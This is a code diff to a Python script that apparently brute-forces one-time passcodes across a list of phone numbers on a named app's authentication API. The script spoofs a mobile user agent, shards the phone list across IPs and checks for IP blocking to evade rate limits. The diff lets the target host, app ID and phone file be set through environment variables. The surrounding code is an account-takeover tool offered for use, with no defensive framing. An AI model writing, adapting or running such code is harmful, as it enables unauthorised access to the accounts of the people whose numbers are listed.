@@ -5,8 +5,10 @@ import json, sys, time, uuid, urllib.request, urllib.error, os
 BASE = "https://api.2bb2.io"
 UA = "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148"
 CODES = ["000000", "123456", "111111"]
-APP = os.environ.get("APP_ID", "io.bb2.client")
-PLAT = os.environ.get("PLATFORM", "ios")
+APP = os.environ.get("OTP_APP") or os.environ.get("APP_ID", "io.bb2.client")
+PLAT = os.environ.get("OTP_PLAT") or os.environ.get("PLATFORM", "ios")
+BASE = os.environ.get("OTP_BASE", "https://api.2bb2.io")
+PHONES_FILE = os.environ.get("PHONES_FILE", "phones.txt")
 REQ_PATH = os.environ.get("OTP_REQ_PATH", "/api/v2/auth/otp/request")
 VER_PATH = os.environ.get("OTP_VER_PATH", "/api/v2/auth/otp/verify")
 SHARD = int(sys.argv[1]) if len(sys.argv) > 1 else 0
@@ -68,7 +70,7 @@ def main():
     print("PROBE shard", SHARD, "ip", ip, "status", code, "req_path", REQ_PATH, "ver_path", VER_PATH, flush=True)
     if code != 200:
         print("IP_BLOCKED", SHARD, flush=True); return
-    phones = [l.strip() for l in open("phones.txt") if l.strip() and not l.startswith("#")]
+    phones = [l.strip() for l in open(PHONES_FILE) if l.strip() and not l.startswith("#")]
     mine = [p for i, p in enumerate(phones) if i % NSHARDS == SHARD]
     print("shard", SHARD, "phones", len(mine), flush=True)
     for p in mine:
